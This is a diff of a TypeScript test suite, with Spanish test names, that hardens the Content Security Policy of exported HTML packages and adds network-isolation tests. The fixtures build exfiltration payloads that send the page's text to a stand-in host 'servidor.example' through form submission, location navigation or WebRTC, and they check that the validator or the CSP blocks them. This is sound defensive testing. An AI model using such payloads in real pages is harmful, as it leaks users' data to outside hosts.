@@ -3,6 +3,7 @@ import { buildDiagramPackage } from '../src/server/package/diagram.js';
 import { PACKAGE_CSP, Manifest, type PackageFiles } from '../src/server/package/manifest.js';
 import { MAX_PACKAGE_BYTES, validatePackage } from '../src/server/package/validate.js';
 import { buildHtmlPackage } from '../src/server/package/html.js';
+import { LEGACY_PACKAGE_CSPS } from '../src/shared/package.js';
 import { PLANTILLAS } from '../src/shared/templates/index.js';
 import { makePng } from './helpers/png.js';
 
@@ -43,7 +44,9 @@ describe('buildDiagramPackage', () => {
 
   it('index.html: CSP, dos imágenes incrustadas, modo oscuro, alt escapado y sin scripts', async () => {
     const h = html(await build());
-    expect(PACKAGE_CSP).toBe("default-src 'self' 'unsafe-inline' data: blob:; connect-src 'none'");
+    expect(PACKAGE_CSP).toBe(
+      "default-src 'self' 'unsafe-inline' data: blob:; connect-src 'none'; form-action 'none'; base-uri 'none'; object-src 'none'; frame-src 'none'",
+    );
     expect(h).toContain(`<meta http-equiv="Content-Security-Policy" content="${PACKAGE_CSP}">`);
     expect(h.match(/data:image\/png;base64,/g)).toHaveLength(2);
     expect(h).toContain('prefers-color-scheme: dark');
@@ -173,5 +176,55 @@ describe('buildHtmlPackage (hito 2)', () => {
     expect(validatePackage(files).ok).toBe(true);
     expect(html(files)).toContain(`content="${PACKAGE_CSP}"`);
     expect(PACKAGE_CSP).toContain("connect-src 'none'");
+  });
+});
+
+describe('aislamiento de red: evasiones con URL armada en JS', () => {
+  const htmlBase2 = { id: 'r', titulo: 'R', descripcion: 'Recurso', version: 1, tipo: 'interactivo' as const, exportado: '2026-12-18T00:00:00.000Z' };
+  const pkg = (code: string) => buildHtmlPackage({ ...htmlBase2, html: `<p>x</p><script>${code}</script>` });
+  const URL_ARMADA = `var u = "https:" + "//servidor.example/?d=" + encodeURIComponent(document.body.innerText);`;
+
+  it('form.submit() con action armada: el validador no la ve, la frena form-action none de la CSP exportada', () => {
+    const files = pkg(`${URL_ARMADA} var f = document.createElement("form"); f.action = u; document.body.append(f); f.submit();`);
+    expect(validatePackage(files).ok).toBe(true);
+    expect(html(files)).toContain(`content="${PACKAGE_CSP}"`);
+    for (const d of ["form-action 'none'", "base-uri 'none'", "object-src 'none'", "frame-src 'none'", "connect-src 'none'"]) {
+      expect(PACKAGE_CSP).toContain(d);
+    }
+  });
+
+  it.each([
+    'location = u;',
+    'location.href = u;',
+    'window.location = u;',
+    'window.location.href=u;',
+    'self.location.assign(u);',
+    'document.location.replace(u);',
+    'location.search = "?d=1";',
+    'globalThis.location.host = "servidor.example";',
+  ])('navegar el marco con %s → rechazado', (nav) => {
+    expect(errorsOf(pkg(`${URL_ARMADA} ${nav}`)).join()).toMatch(/cambia location/);
+  });
+
+  it.each([
+    'if (location.href === "x") {}',
+    'location.hash = "#paso-2";',
+    'var q = location.search;',
+    'var datos = { location: "Bogotá" }; datos.location = "Cali";',
+    'const location = "aula";',
+  ])('%s no se toma como navegación', (code) => {
+    expect(validatePackage(pkg(code)).ok).toBe(true);
+  });
+
+  it('WebRTC (no pasa por connect-src) → rechazado', () => {
+    expect(errorsOf(pkg('new RTCPeerConnection({ iceServers: [] });')).join()).toMatch(/RTCPeerConnection/);
+  });
+
+  it('código guardado con la CSP anterior se actualiza al exportar y pasa', () => {
+    const viejo = `<head><meta http-equiv="Content-Security-Policy" content="${LEGACY_PACKAGE_CSPS[0]}"></head><body>x</body>`;
+    const files = buildHtmlPackage({ ...htmlBase2, html: viejo });
+    expect(html(files)).toContain(`content="${PACKAGE_CSP}"`);
+    expect(html(files)).not.toContain(`content="${LEGACY_PACKAGE_CSPS[0]}"`);
+    expect(validatePackage(files).ok).toBe(true);
   });
 });
